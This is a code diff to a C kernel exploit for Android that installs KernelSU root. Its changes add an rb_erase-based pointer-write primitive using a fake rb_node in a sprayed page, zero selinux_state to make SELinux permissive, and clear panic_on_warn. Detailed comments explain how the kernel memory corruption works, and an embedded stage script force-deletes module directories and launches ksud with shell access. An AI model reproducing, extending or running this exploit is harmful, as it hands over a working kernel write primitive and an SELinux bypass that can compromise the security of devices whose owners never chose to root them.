@@ -892,6 +892,7 @@ static void write_ksu_script(void)
         "#!/system/bin/sh\n"
         "echo \"[ksu] start uid=$(id -u) selinux=$(getenforce)\"\n"
         "grep -E '^(Cap|Seccomp)' /proc/self/status\n"
+
         "echo \"[diag] adb root:\"\n"
         "ls -la /data/adb 2>&1\n"
         "echo \"[diag] ksu:\"\n"
@@ -912,6 +913,7 @@ static void write_ksu_script(void)
         "  find /data/adb/service.d /data/adb/post-fs-data.d -mindepth 1 -delete 2>/dev/null\n"
         "  rm -rf /data/adb/zygisksu /data/adb/ksu/module_configs /data/adb/ksu/.feature_config /data/adb/ksu/.umount 2>/dev/null\n"
         "  rm -f /data/local/tmp/wyssetemp/clean_modules\n"
+        "  sync\n"
         "  echo \"[ksu] cleanup done\"\n"
         "fi\n"
         "PKG=com.resukisu.resukisu\n"
@@ -937,6 +939,9 @@ static void write_ksu_script(void)
         "[ -x \"$KSUD\" ] || KSUD=/data/adb/ksu/bin/ksud\n"
         "if [ ! -x \"$KSUD\" ]; then echo '[ksu] ksud missing'; exit 1; fi\n"
         "echo \"[ksu] ksud=$KSUD pkg=$PKG version=$(\"$KSUD\" --version 2>&1 | head -1)\"\n"
+        "if [ \"$(getenforce)\" = \"Permissive\" ]; then\n"
+        "  dd if=/sys/fs/selinux/policy of=/sys/fs/selinux/load bs=4194304 2>/dev/null; echo \"[ksu] policy reload rc=$?\"\n"
+        "fi\n"
         "\"$KSUD\" late-load --kmi ";
     static const char post[] =
         " --allow-shell --package-name \"$PKG\"\n"
@@ -954,7 +959,7 @@ static void write_ksu_script(void)
         "  [ \"$(cat /proc/$p/comm 2>/dev/null)\" = timer ] && break\n"
         "  p=$(awk '{print $4}' /proc/$p/stat 2>/dev/null)\n"
         "done\n"
-        "if [ -n \"$p\" ] && [ -w /proc/$p/oom_score_adj ]; then\n"
+        "if [ -n \"$p\" ] && [ \"$(cat /proc/$p/comm 2>/dev/null)\" = timer ] && [ -w /proc/$p/oom_score_adj ]; then\n"
         "  echo -1000 > /proc/$p/oom_score_adj 2>/dev/null && "
         "echo \"[ksu] oom guard pid=$p score=$(cat /proc/$p/oom_score_adj)\"\n"
         "fi\n"
@@ -1455,6 +1460,44 @@ static void run_plant_inner(unsigned long long target, int tag, int mode,
             logf("[+] plant%d fake cred off=%#zx blob=%#zx sec=%#llx\n",
                  tag, off, blob, page + blob);
         }
+        else if (mode == 3)
+        {
+            /*
+             * Pointer write with a controlled value: rb_erase stores the
+             * node's parent value (node->__rb_parent_color) into target.
+             * Use pcval = P | 1 where P = page_base + k points at a fake
+             * rb_node inside our sprayed page.  The low bit matters: the
+             * kernel reads bool fields of selinux_state (initialized at +2)
+             * as bit 0 of the byte (tbz/tbnz), so the written byte must be
+             * odd.  A plain aligned pointer (even) reads as "false" even
+             * though it is nonzero!
+             *
+             * rb_erase: parent = pcval & ~3 = P; tmp(target) = target;
+             * *target = pcval; __rb_change_child: P->rb_left (payload[k+0x10]
+             * = target) != node -> writes P->rb_right (payload[k+8]) =
+             * target (inside our page).  rb_next(node) (leftmost case):
+             * parent = P, node == P->rb_right -> node = P, rb_parent(P) =
+             * payload[k] & ~3 = 0 -> returns NULL.
+             */
+            unsigned long long page = V & ~0x1fffULL;
+            size_t k = 0x104;
+
+            if (off < k + 0x60 && off + 0x60 > k)
+                k = 0x704;
+            if (off < k + 0x60 && off + 0x60 > k)
+                k = 0x504;
+            {
+                unsigned long long P = page + k;
+                unsigned long long pcval = P | 1ULL;
+
+                build_payload(payload, off, pcval, target);
+                *(unsigned long long *)(payload + k + 0x00) = 0;
+                *(unsigned long long *)(payload + k + 0x08) = V + 0x78;
+                *(unsigned long long *)(payload + k + 0x10) = target;
+                logf("[+] plant%d ptr pcval=%#llx k=%#zx off=%#zx\n",
+                     tag, pcval, k, off);
+            }
+        }
         else
         {
             build_payload(payload, off, 0, target);
@@ -1681,7 +1724,7 @@ static void run_plant_inner(unsigned long long target, int tag, int mode,
     res->A = V + 0x78;
     res->ok = 1;
     logf("[+] plant%d write mode=%s target=%#llx\n", tag,
-         mode == 2 ? "fake" : "zero", target);
+         mode == 2 ? "fake" : (mode == 3 ? "ptr" : "zero"), target);
     free(payload);
 }
 
@@ -2116,7 +2159,19 @@ int main(int argc, char **argv)
          * cred plant: the self-parent rb_erase trips RB_EMPTY_NODE WARN in
          * timerqueue_del(), and with panic_on_warn=1 that WARN kills the
          * kernel inside release_task() before rb_erase() reaches the target.
+         *
+         * The zero write must hit selinux_state at offset 0.  The old
+         * target selinux_state-7 also zeroed 7 bytes of the last bucket of
+         * sel_netport_hash (which sits right before selinux_state) and
+         * caused a delayed list_add BUG / kernel panic in sel_netport_sid()
+         * on the next DNS bind hashing to that bucket.  Writing at the
+         * struct start only clears enforcing/checkreqprot/initialized and
+         * policycap[0..4]; runtime enforcement still follows `enforcing`,
+         * which the stage script sets back to 1 after late-load.
          */
+        if (read_panic_on_warn() > 0)
+            stage_write(kp->panic_on_warn_static + g_slide, 0,
+                        "panic_on_warn", raw, NULL);
         for (int round = 1; round <= 8; round++)
         {
             char eb[8] = {0};
@@ -2131,12 +2186,23 @@ int main(int argc, char **argv)
                 break;
             logf("[fake] selinux still %s; plant %d\n", eb[0] ? eb : "?",
                  round);
-            stage_write(kp->selinux_state_static + g_slide - 7, 0,
+            stage_write(kp->selinux_state_static + g_slide, 0,
                         "selinux", raw, NULL);
         }
-        if (read_panic_on_warn() != 0)
-            stage_write(kp->panic_on_warn_static + g_slide, 0,
-                        "panic_on_warn", raw, NULL);
+        /*
+         * selinux_state[0..7] are now zero: enforcing=0 (permissive),
+         * checkreqprot=0, initialized=0 and policycap[0..4]=0.  Put a
+         * nonzero value back into the initialized byte (offset 2) with the
+         * pointer-write plant: otherwise security_context_to_sid() returns
+         * SECINITSID_KERNEL for every context and KernelSU cannot resolve
+         * u:r:ksu:s0 (su would stay in the kernel domain).  The 8-byte
+         * pointer also dirties the policycap bools; the stage script
+         * reloads the stock policy from /sys/fs/selinux/policy right after
+         * this (while permissive) which restores the exact capability
+         * bitmap via security_load_policycaps().
+         */
+        stage_write(kp->selinux_state_static + g_slide + 2, 3,
+                    "selinux_init", raw, NULL);
         for (int round = 1; round <= 8 && !active; round++)
         {
             struct child_report rep;
